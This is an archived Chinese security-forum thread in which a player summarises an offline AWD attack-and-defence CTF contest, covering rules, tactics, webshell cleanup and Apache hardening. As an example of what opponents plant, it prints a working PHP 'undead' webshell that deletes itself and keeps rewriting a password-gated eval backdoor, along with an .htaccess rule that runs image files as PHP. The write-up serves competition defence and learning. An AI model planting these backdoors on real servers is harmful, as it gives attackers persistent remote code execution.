@@ -1,0 +1,110 @@
+<!doctype html><html lang="zh-CN"><head><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1">
+<meta name="referrer" content="no-referrer"><meta http-equiv="Content-Security-Policy" content="default-src 'none'; img-src 'self' file:; style-src 'self' 'unsafe-inline'; script-src 'self'; base-uri 'none'; form-action 'self' file:">
+<title>自己一次线下AWD线下赛总结 · ParrotSec 中文社区</title><link rel="icon" href="../../../uploads/default/original/1X/eb84ebb9b07176c8f852466e6c8b17a1e4495f96.png"><link rel="stylesheet" href="../../../style.css"><script src="../../../base.js"></script>
+</head><body><svg xmlns="http://www.w3.org/2000/svg" style="display:none">
+<symbol id="search" viewBox="0 0 24 24"><circle cx="10" cy="10" r="7.6"/><path d="m16 16 6 6"/></symbol>
+<symbol id="sun" viewBox="0 0 24 24"><circle cx="12" cy="12" r="5"/><path d="M12 1v3m0 16v3M1 12h3m16 0h3M4 4l2 2m12 12 2 2M4 20l2-2M18 6l2-2"/></symbol>
+<symbol id="moon" viewBox="0 0 24 24"><path d="M21 14.5A9.7 9.7 0 0 1 9.5 3 9.5 9.5 0 1 0 21 14.5Z"/></symbol>
+<symbol id="heart" viewBox="0 0 24 24"><path d="M12 21S2 14.6 2 8a5.4 5.4 0 0 1 10-2 5.4 5.4 0 0 1 10 2c0 6.6-10 13-10 13Z"/></symbol>
+<symbol id="reply" viewBox="0 0 24 24"><path d="M5 17a8 8 0 0 1-3-6c0-5 4-8 10-8s10 3.5 10 8-4 8-10 8q-1.5 0-3-.4L4 21Z"/></symbol>
+<symbol id="shuffle" viewBox="0 0 24 24"><path d="M2 5h3c6 0 7 14 13 14h4m-3-3 3 3-3 3M2 19h3c6 0 7-14 13-14h4m-3-3 3 3-3 3"/></symbol></svg><header class="top"><div class="wrap bar"><a class="brand" href="../../../archive.html"><img src="../../../uploads/default/original/1X/505ecd3c18e525c1e7c4433f0c0c98382d1ba53a.png" alt="">ParrotSec<span>中文社区</span></a>
+<form role="search" action="../../../archive.html"><svg aria-hidden="true"><use href="#search"/></svg><input name="q" type="search" aria-label="搜索主题、回复或作者" placeholder="搜索主题、回复或作者" autocomplete="off"></form><button class="mode" aria-label="切换到浅色"><svg aria-hidden="true"><use href="#sun"/></svg></button></div></header><main class="wrap thread"><nav class="crumbs"><a href="../../../archive.html">← 全部主题</a> / <a href="../../../archive.html?cat=7"><i class="dot" style="background:#6694ec"></i>渗透测试相关</a></nav><h1>自己一次线下AWD线下赛总结</h1>
+<div class="summary">2019-07-07　·　2 条回复　·　4,415 次浏览</div><article id="p1" class="post"><div class="posthead"><img loading="lazy" class="av" src="../../../uploads/default/original/2X/6/61b6fd75312f5e131b51c4488bd0a8d6b4699a7e.jpeg" alt=""><a class="author" href="../../../archive.html?author=StarkChristmas">StarkChristmas</a><time class="stamp">2019-07-07 19:57</time><a href="#p1" class="number">#1</a></div><div class="text"><h1>自己一次线下AWD线下赛总结</h1>
+<p>6号的时候参加了技协杯awd线下攻防赛，虽然被打的很惨，但tm很涨教训，感觉联通的那队有套路，8队6队都没防，一直在攻击，我靠，光辉之间那厮近9000多分。。。</p>
+<hr>
+<p>AWD即Attack With Defence，一般awd团队赛都是三个人共同维护一台机器或者多台机器，两台Web，一台pwn，利用漏洞攻击其队的flag得分，其他队伍提交了你的flag你就会失分，那么此时就需要团队协作防御和攻击所维护的服务器</p>
+<h2>关于AWD一些固定规则：</h2>
+<ul>
+<li>一般分配Web服务器，Pwn服务器，服务器或叫做Gamebox（多数为Linux）某处存在flag</li>
+<li>可能会提供一台流量分析虚拟机，可以下载流量文件进行数据分析（没遇到过）</li>
+<li>flag在主办方的设定下每隔一定时间（通常是5分钟）刷新一轮</li>
+<li>各队一般都有自己的初始分数，flag一旦被其他队伍拿走，该队扣除一定积分，其他队伍得分</li>
+<li>主办方会对每个队伍的服务进行check，服务宕机扣除分数</li>
+<li>一般每个队伍会给一个低权限用户，非root权限</li>
+</ul>
+<h2>awd赛前技巧</h2>
+<p>赛前一定要把线下所有用到的脚本在本地在跑一下，一些python常用库，<br>
+比赛时候，出现一血只要不是自己，看到谁被打了立马就去打被攻击打那个人，短时间内肯定来不及修复，自己被打了，可以去看流量，比赛过程中如果实在发现不了漏洞，可以多观察一下流量</p>
+<h2>防守技巧</h2>
+<h3>Web题加固</h3>
+<ul>
+<li>代码层，是否有webshell，是否有rce漏洞</li>
+<li>中间件层，apache解析漏洞，目录遍历等</li>
+<li>其他服务，mysql未授权访问什么的</li>
+</ul>
+<h2>内存马</h2>
+<p>awd中最头疼的应该就是不死马了，可以打别人，别人也会向你服务器种不死马<br>
+比如像如下：</p>
+<pre><code>&lt;?php
+ignore_user_abort(true);
+set_time_limit(0);
+unlink(__FILE__);
+$file = '2.php';
+$code = '&lt;?php if(md5($_GET["pass"])=="1a1dc91c907325c69271ddf0c944bc72"){@eval($_POST[a]);} ?&gt;';
+while (1){
+    file_put_contents($file,$code);
+    usleep(5000);
+}
+?&gt;
+</code></pre>
+<pre><code>我们如何发现它？
+ls -a
+如何解决？
+rm .webshell.php &amp;&amp; mkdir .webshell.php //建立一个和不死马一样名字的文件夹，这样不死马就写不进去了
+完全杀死不死马，得清理内存
+ps -aux|grep 'www-data'|awk'{print$2}'|xargs kill -9 // 杀进程得在root或者www-data权限下
+</code></pre>
+<h2>webshell查杀</h2>
+<p>因为比赛现场大多数都是没有网盾，所以你的webshell扫描工具联网是用不了的，<br>
+一定要选择可以离线使用的webshell查杀工具，可以选择D盾，但距离比赛前一天一定要升级一下裤<br>
+长亭的牡云扫描器也是可以离线使用的</p>
+<h2>web加固</h2>
+<p>其他rce漏洞</p>
+<ul>
+<li>反序列化，命令注入等</li>
+<li>赛前一定把常用的各种cms都准备一遍，一般外国的比较多，代码实在审计不出来直接把代码覆盖，cms最新的漏洞，怎么利用赛场你要做的不光是防住，更多的是攻击，所以怎么代码审计能力一定要有</li>
+<li>其他的漏洞，就是一些常见的；<br>
+sql注入<br>
+XXE<br>
+SSRF<br>
+… …</li>
+</ul>
+<p>根据敏感关键字回溯参数传递过程</p>
+<ul>
+<li>.htaccess时常就会被当作后门使用，要注意，比如</li>
+</ul>
+<pre><code>&lt;FilesMatch "\.(gif|jpe?g|png)$"&gt;
+SetHandler application/x-httpd-php
+&lt;/FilesMatch&gt;
+</code></pre>
+<h2>Apache安全加固</h2>
+<ul>
+<li>账号设置</li>
+</ul>
+<p>以专门的用户账号和用户组运行apache服务，这里要说明要熟悉不同系统apache.conf，httpd.conf的位置，centos，debian，ubuntu等<br>
+根据需要，为apache服务创建用户及用户组，如果没有设置用户和组，则新建用户，并在apache配置文件中进行指定</p>
+<p>创建apache用户组</p>
+<pre><code>groupadd Apache
+</code></pre>
+<p>创建apache用户并加入apache用户组</p>
+<pre><code>useradd apache -g Apache
+</code></pre>
+<p>将下面两行设置参数加入apache配置文件http.conf,debian下可能是etc下的apache2/apache2.conf</p>
+<pre><code>User apache
+Group apache
+</code></pre>
+<p>检查httpd.conf或者是apache2.conf配置文件中是否允许使用非专用账号运行（如root）apache服务<br>
+默认设置一般即符合要求，linux系统中默认使用apache或者nobody用户</p>
+<ul>
+<li>授权设置</li>
+</ul>
+<p>严格控制apache主目录的访问权限，非超级用户不能修改该目录中的内容<br>
+aoache 的主目录应对于apache server配置文件httpd.conf中的Server Root控制项，设置为：<br>
+Server Root /usr/local/apahe</p>
+<p>判定条件 非超级用户不能修改该目录的内容<br>
+检测操作：常识进行修改，看是否能修改目录中的内容<br>
+该目录一般设置为/etc/httpd目录，默认情况下属root 用户，其他用户不鞥修改目录中文件</p>
+<hr>
+<p>先去吃饭，回来在更新</p></div><div class="actions"><span><svg aria-hidden="true"><use href="#heart"/></svg>4</span></div></article><article id="p2" class="post"><div class="posthead"><img loading="lazy" class="av" src="../../../uploads/default/original/2X/e/ec8d4161a35a4861273b739725cf314b901d7677.png" alt=""><a class="author" href="../../../archive.html?author=TrojanAZhen">TrojanAZhen</a><time class="stamp">2019-07-07 20:13</time><a href="#p2" class="number">#2</a></div><div class="text"><p><strong>刺激啊，小伙计，学习学习</strong></p></div><div class="actions"><span><svg aria-hidden="true"><use href="#heart"/></svg>0</span></div></article><article id="p3" class="post"><div class="posthead"><img loading="lazy" class="av" src="../../../uploads/default/original/2X/4/48c64385494073faf37a3e6ea7f1e42c554b6b40.jpeg" alt=""><a class="author" href="../../../archive.html?author=Grey">Grey</a><time class="stamp">2019-07-07 21:27</time><a href="#p3" class="number">#3</a></div><div class="text"><p>大佬就是不一样</p></div><div class="actions"><span><svg aria-hidden="true"><use href="#heart"/></svg>0</span></div></article>
+<nav class="prevnext"><a href="../../../archive.html?cat=7">← 返回板块</a><a href="#p1">回到首帖 ↑</a></nav></main>
+<dialog aria-label="查看原图"><img alt=""><a target="_blank" rel="noopener">打开原图 ↗</a><button>关闭</button></dialog><footer class="wrap foot"><a href="../../../index.html">parrotsec-cn.org　·　2017 — 2026</a><a href="../../../all.html">主题总目</a><a href="https://github.com/ParrotSec-CN" rel="noopener noreferrer">GitHub ↗</a></footer></body></html>
